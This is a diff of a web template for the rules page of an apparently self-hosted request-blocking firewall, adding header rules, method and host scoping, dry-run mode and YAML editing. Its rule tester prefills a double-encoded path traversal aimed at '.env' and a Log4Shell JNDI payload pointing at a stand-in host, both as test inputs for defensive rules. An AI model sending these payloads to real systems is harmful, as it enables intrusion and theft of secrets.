@@ -2,86 +2,206 @@
 {% from 'partials/_icons.html' import icon %}
 
 {% block content %}
-<div class="space-y-5" x-data="{ addRuleModal: false, importModal: false, testerOpen: true }">
+<div
+  class="space-y-5"
+  x-data="{
+    addRuleModal: false,
+    addRuleMode: 'form',
+    testerOpen: (function(){ try { return localStorage.getItem('fairway-rule-tester-open') === '1'; } catch(e) { return false; } })(),
+    toggleTester() {
+      this.testerOpen = !this.testerOpen;
+      try { localStorage.setItem('fairway-rule-tester-open', this.testerOpen ? '1' : '0'); } catch(e) {}
+    },
+    showHeaderTest: false,
+    newTarget: 'path',
+    newAction: 'instant_ban',
+    newBanDur: '86400'
+  }"
+>
   <!-- Header Actions -->
   <div class="flex flex-wrap items-center justify-between gap-3">
     <div class="tabs tabs-box bg-base-100 border border-base-content/10 p-1">
       <a href="{{ url_for('ui.rules', tab='url_rules') }}" class="tab tab-sm {{ 'bg-primary text-primary-content rounded-md' if tab == 'url_rules' else '' }}">
-        URL &amp; Header Rules
+        URL &amp; Header Rules <span class="ml-1.5 font-mono tabular-nums text-[11px] opacity-80">({{ total_url_rules }})</span>
       </a>
       <a href="{{ url_for('ui.rules', tab='scenarios') }}" class="tab tab-sm {{ 'bg-primary text-primary-content rounded-md' if tab == 'scenarios' else '' }}">
-        Behavioral Scenarios
+        Behavioral Scenarios <span class="ml-1.5 font-mono tabular-nums text-[11px] opacity-80">({{ total_scenarios }})</span>
       </a>
     </div>
 
     <div class="flex flex-wrap items-center gap-2">
-      <a href="{{ url_for('ui.export_rules_yaml') }}" class="btn btn-sm btn-ghost border border-base-content/15 gap-1.5">
-        {{ icon('download', 'w-3.5 h-3.5') }} Export YAML
-      </a>
-      <button type="button" @click="importModal = true" class="btn btn-sm btn-ghost border border-base-content/15 gap-1.5">
-        {{ icon('upload', 'w-3.5 h-3.5') }} Import YAML
+      <!-- Visual | YAML View Switcher -->
+      <div class="join border border-base-content/10 rounded-lg bg-base-100 p-0.5 text-xs">
+        <a
+          href="{{ url_for('ui.rules', tab=(from_tab if tab == 'yaml' else tab)) }}"
+          class="px-2.5 py-1 rounded-md font-medium transition-colors {{ 'bg-primary text-primary-content' if tab != 'yaml' else 'text-base-content/60 hover:text-base-content' }}"
+        >Visual</a>
+        <a
+          href="{{ url_for('ui.rules', tab='yaml', **{'from': (from_tab if tab == 'yaml' else tab)}) }}"
+          class="px-2.5 py-1 rounded-md font-mono font-medium transition-colors {{ 'bg-primary text-primary-content' if tab == 'yaml' else 'text-base-content/60 hover:text-base-content' }}"
+        >YAML</a>
+      </div>
+
+      <button
+        type="button"
+        hx-get="{{ url_for('ui.partial_presets_modal') }}"
+        hx-target="#rules-modal-slot"
+        class="btn btn-sm btn-ghost border border-base-content/15 gap-1.5"
+      >
+        {{ icon('package', 'w-3.5 h-3.5') }} Preset Packs
       </button>
+      {% if tab == 'scenarios' %}
+      <button
+        type="button"
+        hx-get="{{ url_for('ui.partial_new_scenario_modal') }}"
+        hx-target="#rules-modal-slot"
+        class="btn btn-sm btn-primary gap-1.5"
+      >
+        {{ icon('plus', 'w-4 h-4') }} Add Scenario
+      </button>
+      {% elif tab == 'url_rules' %}
       <button type="button" @click="addRuleModal = true" class="btn btn-sm btn-primary gap-1.5">
         {{ icon('plus', 'w-4 h-4') }} Add URL Rule
       </button>
+      {% endif %}
     </div>
   </div>
 
-  <!-- Live URL Rule Tester -->
+  <!-- Live URL Rule Tester (contextual to URL & Header Rules tab) -->
+  {% if tab == 'url_rules' %}
   <div class="bg-base-100 border border-base-content/10 rounded-xl overflow-hidden">
-    <button type="button" @click="testerOpen = !testerOpen" class="w-full px-5 py-3 flex items-center justify-between text-left bg-base-200/40 hover:bg-base-200/70 transition-colors">
+    <button type="button" @click="toggleTester()" class="w-full px-5 py-3 flex items-center justify-between text-left bg-base-200/40 hover:bg-base-200/70 transition-colors">
       <div class="flex items-center gap-2">
         <span class="text-primary">{{ icon('sliders', 'w-4 h-4') }}</span>
-        <span class="text-sm font-semibold">Live URL Rule Tester</span>
-        <span class="text-xs text-base-content/50 hidden sm:inline">Preview 2-pass percent-decoding, path normalization, and rule match</span>
+        <span class="text-sm font-semibold">Live URL &amp; Header Rule Tester</span>
+        <span class="text-xs text-base-content/50 hidden sm:inline">Preview 2-pass decoding, method/host scoping, and all matching rules</span>
       </div>
       <span class="text-xs text-base-content/55" x-text="testerOpen ? 'Hide' : 'Show'"></span>
     </button>
-    <div x-show="testerOpen" class="p-5 border-t border-base-content/10 space-y-4">
+    <div x-show="testerOpen" x-cloak class="p-5 border-t border-base-content/10 space-y-4">
       <form
         hx-post="{{ url_for('ui.test_url_rule_match') }}"
         hx-target="#rule-test-result"
-        class="grid grid-cols-1 md:grid-cols-4 gap-3 items-end"
+        class="space-y-3"
       >
-        <div>
-          <label for="rule-test-host" class="text-[11px] uppercase tracking-wider text-base-content/50">Host</label>
-          <input id="rule-test-host" type="text" name="host" value="app.example.com" class="input input-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono text-xs">
-        </div>
-        <div class="md:col-span-2">
-          <label for="rule-test-url" class="text-[11px] uppercase tracking-wider text-base-content/50">URL + Query</label>
-          <input id="rule-test-url" type="text" name="url" value="/%252e%252e/%252eenv?foo=bar" class="input input-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono text-xs">
-        </div>
-        <div class="flex gap-2">
-          <div class="flex-1">
-            <label for="rule-test-ua" class="text-[11px] uppercase tracking-wider text-base-content/50">User-Agent</label>
-            <input id="rule-test-ua" type="text" name="ua" value="Mozilla/5.0" class="input input-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono text-xs">
+        <div class="grid grid-cols-1 md:grid-cols-4 gap-3 items-end">
+          <div class="grid grid-cols-3 gap-2">
+            <div>
+              <label for="rule-test-method" class="text-[11px] uppercase tracking-wider text-base-content/50">Method</label>
+              <select id="rule-test-method" name="method" class="select select-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono text-xs">
+                {% for m in ('GET', 'POST', 'PUT', 'PATCH', 'DELETE', 'HEAD', 'OPTIONS', 'TRACE') %}
+                <option value="{{ m }}">{{ m }}</option>
+                {% endfor %}
+              </select>
+            </div>
+            <div class="col-span-2 min-w-0">
+              <label for="rule-test-host" class="text-[11px] uppercase tracking-wider text-base-content/50">Host</label>
+              <input id="rule-test-host" type="text" name="host" value="app.example.com" class="input input-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono text-xs">
+            </div>
           </div>
-          <button type="submit" class="btn btn-sm btn-primary self-end">Test</button>
+          <div class="md:col-span-2">
+            <label for="rule-test-url" class="text-[11px] uppercase tracking-wider text-base-content/50">URL + Query</label>
+            <input id="rule-test-url" type="text" name="url" value="/%252e%252e/%252eenv?foo=bar" class="input input-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono text-xs">
+          </div>
+          <div class="flex gap-2">
+            <div class="flex-1 min-w-0">
+              <label for="rule-test-ua" class="text-[11px] uppercase tracking-wider text-base-content/50">User-Agent</label>
+              <input id="rule-test-ua" type="text" name="ua" value="Mozilla/5.0" class="input input-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono text-xs">
+            </div>
+            <button type="submit" class="btn btn-sm btn-primary self-end">Test</button>
+          </div>
+        </div>
+
+        <div class="flex items-center justify-between">
+          <button type="button" @click="showHeaderTest = !showHeaderTest" class="text-xs text-primary hover:underline">
+            <span x-text="showHeaderTest ? 'Hide custom header input' : '+ Test custom request header (e.g. Referer)'"></span>
+          </button>
+        </div>
+
+        <div x-show="showHeaderTest" x-cloak class="grid grid-cols-3 gap-3">
+          <div>
+            <label for="rule-test-hdr-name" class="text-[11px] uppercase tracking-wider text-base-content/50">Header Name</label>
+            <input id="rule-test-hdr-name" type="text" name="header_name" placeholder="Referer" class="input input-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono text-xs">
+          </div>
+          <div class="col-span-2">
+            <label for="rule-test-hdr-val" class="text-[11px] uppercase tracking-wider text-base-content/50">Header Value</label>
+            <input id="rule-test-hdr-val" type="text" name="header_value" placeholder="${jndi:ldap://evil.example/a}" class="input input-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono text-xs">
+          </div>
         </div>
       </form>
       <div id="rule-test-result"></div>
     </div>
   </div>
+  {% endif %}
+
+  <!-- Search & Filter Bar -->
+  {% if tab != 'yaml' %}
+  <form
+    id="rules-filter-form"
+    hx-get="{{ url_for('ui.partial_rules_content') }}"
+    hx-target="#rules-content-wrap"
+    hx-trigger="change, keyup changed delay:250ms from:input[name='q']"
+    class="bg-base-100 border border-base-content/10 rounded-xl p-3.5 flex flex-wrap items-center gap-3"
+  >
+    <input type="hidden" name="tab" value="{{ tab }}">
+    <div class="relative flex-1 min-w-[220px]">
+      <span class="absolute left-3 top-1/2 -translate-y-1/2 text-base-content/40">{{ icon('search', 'w-4 h-4') }}</span>
+      <input
+        type="text"
+        name="q"
+        value="{{ q }}"
+        aria-label="Filter rules and scenarios"
+        placeholder="{{ 'Search rules by name, pattern, host, method...' if tab == 'url_rules' else 'Search scenarios by name, kind, host, path...' }}"
+        class="input input-sm w-full pl-9 bg-base-200 border border-base-content/10 font-mono text-xs"
+      >
+    </div>
+
+    {% if tab == 'url_rules' %}
+    <select name="category" aria-label="Filter by category" class="select select-sm bg-base-200 border border-base-content/10 text-xs">
+      <option value="">All Categories</option>
+      {% for cat in categories %}
+      <option value="{{ cat }}" {{ 'selected' if category_filter == cat }}>{{ cat }}</option>
+      {% endfor %}
+    </select>
+    {% endif %}
+
+    <select name="status" aria-label="Filter by status" class="select select-sm bg-base-200 border border-base-content/10 text-xs">
+      {% for val, lbl in [('all', 'All Statuses'), ('enabled', 'Enforcing'), ('dry_run', 'Dry-Run'), ('disabled', 'Disabled')] %}
+      <option value="{{ val }}" {{ 'selected' if status_filter == val }}>{{ lbl }}</option>
+      {% endfor %}
+    </select>
+  </form>
+  {% endif %}
 
   <!-- Rules / Scenarios Content -->
   <div id="rules-content-wrap">
     {% include 'partials/rules_content.html' %}
   </div>
 
-  <!-- Add URL Rule Modal -->
+  <!-- Dynamic HTMX Modal Slot (Edit URL Rule, Add/Edit Scenario, Preset Packs) -->
+  <div id="rules-modal-slot"></div>
+
+  <!-- Add URL Rule Modal (Form | YAML) -->
   <div x-show="addRuleModal" x-cloak class="fixed inset-0 z-50 flex items-center justify-center bg-black/60 backdrop-blur-xs p-4">
-    <div @click.outside="addRuleModal = false" class="bg-base-100 border border-base-content/10 rounded-xl w-full max-w-lg p-6 space-y-4 shadow-2xl">
-      <div class="flex items-center justify-between">
+    <div @click.outside="addRuleModal = false" class="bg-base-100 border border-base-content/10 rounded-xl w-full max-w-2xl max-h-[90vh] overflow-y-auto p-6 space-y-4 shadow-2xl">
+      <div class="flex flex-wrap items-center justify-between gap-3 border-b border-base-content/10 pb-3">
         <h3 class="text-base font-semibold">Add URL / Header Rule</h3>
-        <button type="button" @click="addRuleModal = false" class="btn btn-ghost btn-xs btn-square">{{ icon('x') }}</button>
+        <div class="flex items-center gap-2">
+          <div class="join border border-base-content/10 rounded-lg bg-base-200 p-0.5 text-xs">
+            <button type="button" @click="addRuleMode = 'form'" class="px-2.5 py-1 rounded-md font-medium transition-colors" :class="addRuleMode === 'form' ? 'bg-primary text-primary-content' : 'text-base-content/65 hover:text-base-content'">Form</button>
+            <button type="button" @click="addRuleMode = 'yaml'" class="px-2.5 py-1 rounded-md font-mono font-medium transition-colors" :class="addRuleMode === 'yaml' ? 'bg-primary text-primary-content' : 'text-base-content/65 hover:text-base-content'">YAML</button>
+          </div>
+          <button type="button" @click="addRuleModal = false" class="btn btn-ghost btn-xs btn-square">{{ icon('x') }}</button>
+        </div>
       </div>
       <form
+        x-show="addRuleMode === 'form'"
         hx-post="{{ url_for('ui.create_url_rule') }}"
         hx-target="#rules-content-wrap"
         @htmx:after-request="if($event.detail.successful) addRuleModal = false"
         class="space-y-3 text-xs"
       >
-        <div class="grid grid-cols-2 gap-3">
+        <div class="grid grid-cols-1 sm:grid-cols-2 gap-3">
           <div>
             <label for="rule-name" class="font-medium text-base-content/75">Name</label>
             <input id="rule-name" type="text" name="name" required placeholder="WordPress XMLRPC Trap" class="input input-sm w-full mt-1 bg-base-200 border border-base-content/10">
@@ -94,11 +214,12 @@
         <div class="grid grid-cols-3 gap-3">
           <div>
             <label for="rule-target" class="font-medium text-base-content/75">Target</label>
-            <select id="rule-target" name="target" class="select select-sm w-full mt-1 bg-base-200 border border-base-content/10">
+            <select id="rule-target" name="target" x-model="newTarget" class="select select-sm w-full mt-1 bg-base-200 border border-base-content/10">
               <option value="path">path</option>
               <option value="query">query</option>
               <option value="path_and_query">path_and_query</option>
               <option value="user_agent">user_agent</option>
+              <option value="header">header</option>
             </select>
           </div>
           <div>
@@ -112,59 +233,97 @@
           </div>
           <div>
             <label for="rule-action" class="font-medium text-base-content/75">Action</label>
-            <select id="rule-action" name="action" class="select select-sm w-full mt-1 bg-base-200 border border-base-content/10">
+            <select id="rule-action" name="action" x-model="newAction" class="select select-sm w-full mt-1 bg-base-200 border border-base-content/10">
               <option value="instant_ban">instant_ban</option>
               <option value="block_and_count">block_and_count</option>
               <option value="log_only">log_only</option>
             </select>
           </div>
         </div>
+        <div x-show="newTarget === 'header'" x-cloak>
+          <label for="rule-header-name" class="font-medium text-base-content/75">Header Name</label>
+          <input id="rule-header-name" type="text" name="header_name" placeholder="Referer or X-Forwarded-Host" class="input input-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono">
+        </div>
         <div>
           <label for="rule-patterns" class="font-medium text-base-content/75">Patterns (one per line)</label>
           <textarea id="rule-patterns" name="patterns" rows="3" required placeholder="/xmlrpc.php&#10;/wp-login.php" class="textarea textarea-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono"></textarea>
         </div>
-        <div class="grid grid-cols-2 gap-3">
+        <div>
+          <label for="rule-methods" class="font-medium text-base-content/75">HTTP Methods (optional comma-separated, blank = all)</label>
+          <input id="rule-methods" type="text" name="methods" placeholder="POST, TRACE" class="input input-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono">
+        </div>
+        <div class="grid grid-cols-1 sm:grid-cols-2 gap-3">
+          <div>
+            <label for="rule-include-hosts" class="font-medium text-base-content/75">Include Hosts (optional, supports *.example.com)</label>
+            <input id="rule-include-hosts" type="text" name="include_hosts" placeholder="wp.example.com" class="input input-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono">
+          </div>
           <div>
             <label for="rule-exclude-hosts" class="font-medium text-base-content/75">Exclude Hosts (comma-separated)</label>
             <input id="rule-exclude-hosts" type="text" name="exclude_hosts" placeholder="blog.example.com" class="input input-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono">
           </div>
+        </div>
+        <div x-show="newAction === 'block_and_count'" x-cloak class="grid grid-cols-2 gap-3 p-3 rounded-lg bg-base-200/60 border border-base-content/10">
           <div>
-            <label for="rule-ban-duration" class="font-medium text-base-content/75">Ban Duration (sec)</label>
-            <input id="rule-ban-duration" type="number" name="ban_duration_sec" value="86400" min="60" class="input input-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono">
+            <label for="rule-count-threshold" class="font-medium text-base-content/75">Count Threshold (hits)</label>
+            <input id="rule-count-threshold" type="number" name="count_threshold" value="3" min="1" class="input input-sm w-full mt-1 bg-base-100 border border-base-content/10 font-mono">
           </div>
+          <div>
+            <label for="rule-count-window" class="font-medium text-base-content/75">Count Window (sec)</label>
+            <input id="rule-count-window" type="number" name="count_window_sec" value="300" min="10" class="input input-sm w-full mt-1 bg-base-100 border border-base-content/10 font-mono">
+          </div>
+        </div>
+        <div class="grid grid-cols-1 sm:grid-cols-2 gap-3 items-end">
+          <div>
+            <div class="flex items-center justify-between">
+              <label for="rule-ban-duration" class="font-medium text-base-content/75">Ban Duration (sec)</label>
+              <div class="flex gap-1">
+                {% for sec, lbl in [('3600', '1h'), ('14400', '4h'), ('86400', '24h'), ('604800', '7d')] %}
+                <button type="button" @click="newBanDur = '{{ sec }}'" class="px-1.5 py-0.2 rounded text-[10px] font-mono border border-base-content/15" :class="newBanDur === '{{ sec }}' ? 'bg-primary/15 text-primary border-primary/30' : 'bg-base-200'">{{ lbl }}</button>
+                {% endfor %}
+              </div>
+            </div>
+            <input id="rule-ban-duration" type="number" name="ban_duration_sec" x-model="newBanDur" min="60" class="input input-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono">
+          </div>
+          <label class="label cursor-pointer justify-start gap-2 py-1">
+            <input type="checkbox" name="dry_run" value="1" class="toggle toggle-xs toggle-warning">
+            <span class="font-medium text-warning">Start in Dry-Run mode</span>
+          </label>
         </div>
         <div class="flex justify-end gap-2 pt-2">
           <button type="button" @click="addRuleModal = false" class="btn btn-sm btn-ghost">Cancel</button>
           <button type="submit" class="btn btn-sm btn-primary">Save Rule</button>
         </div>
       </form>
-    </div>
-  </div>
 
-  <!-- Import YAML Modal -->
-  <div x-show="importModal" x-cloak class="fixed inset-0 z-50 flex items-center justify-center bg-black/60 backdrop-blur-xs p-4">
-    <div @click.outside="importModal = false" class="bg-base-100 border border-base-content/10 rounded-xl w-full max-w-lg p-6 space-y-4 shadow-2xl">
-      <div class="flex items-center justify-between">
-        <h3 class="text-base font-semibold">Import YAML Configuration</h3>
-        <button type="button" @click="importModal = false" class="btn btn-ghost btn-xs btn-square">{{ icon('x') }}</button>
-      </div>
-      <form action="{{ url_for('ui.import_rules_yaml') }}" method="post" enctype="multipart/form-data" class="space-y-3 text-xs">
-        <input type="hidden" name="csrf_token" value="{{ csrf_token }}">
-        <div>
-          <label for="import-yaml-file" class="font-medium text-base-content/75">Upload YAML File</label>
-          <input id="import-yaml-file" type="file" name="yaml_file" accept=".yaml,.yml" class="file-input file-input-sm w-full mt-1 bg-base-200 border border-base-content/10">
+      <!-- Add URL Rule YAML Mode -->
+      <form
+        x-show="addRuleMode === 'yaml'"
+        x-cloak
+        hx-post="{{ url_for('ui.create_url_rule_yaml') }}"
+        hx-target="#rules-content-wrap"
+        @htmx:after-request="if($event.detail.successful) addRuleModal = false"
+        class="space-y-3 text-xs"
+      >
+        <div class="flex items-center justify-between">
+          <label for="add-rule-yaml-text" class="font-medium text-base-content/75">URL Rule YAML (single mapping or <code class="font-mono">url_rules:</code> list)</label>
+          <button type="button" @click="copyText($refs.addRuleYaml.value, $el)" class="btn btn-ghost btn-xs border border-base-content/10">Copy</button>
         </div>
-        <div>
-          <label for="import-yaml-text" class="font-medium text-base-content/75">Or Paste YAML</label>
-          <textarea id="import-yaml-text" name="yaml_text" rows="5" placeholder="version: 1&#10;url_rules: []" class="textarea textarea-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono"></textarea>
-        </div>
-        <label class="label cursor-pointer justify-start gap-2">
-          <input type="checkbox" name="replace" value="1" class="checkbox checkbox-xs checkbox-warning">
-          <span>Replace existing rules/scenarios/blocklists/allowlists</span>
-        </label>
-        <div class="flex justify-end gap-2 pt-2">
-          <button type="button" @click="importModal = false" class="btn btn-sm btn-ghost">Cancel</button>
-          <button type="submit" class="btn btn-sm btn-primary">Import Config</button>
+        <textarea
+          id="add-rule-yaml-text"
+          x-ref="addRuleYaml"
+          name="yaml_text"
+          rows="16"
+          spellcheck="false"
+          @keydown.tab.prevent="handleYamlTab($event)"
+          class="textarea textarea-sm w-full bg-base-300 border border-base-content/10 font-mono text-xs"
+        >{{ starter_url_rule_yaml }}</textarea>
+        <div id="add-rule-yaml-error"></div>
+        <div class="flex items-center justify-between pt-2 border-t border-base-content/10">
+          <span class="text-[11px] text-base-content/50">Omit <code class="font-mono">id</code> to auto-generate one, or set an explicit ID.</span>
+          <div class="flex gap-2">
+            <button type="button" @click="addRuleModal = false" class="btn btn-sm btn-ghost">Cancel</button>
+            <button type="submit" class="btn btn-sm btn-primary">Save YAML</button>
+          </div>
         </div>
       </form>
     </div>
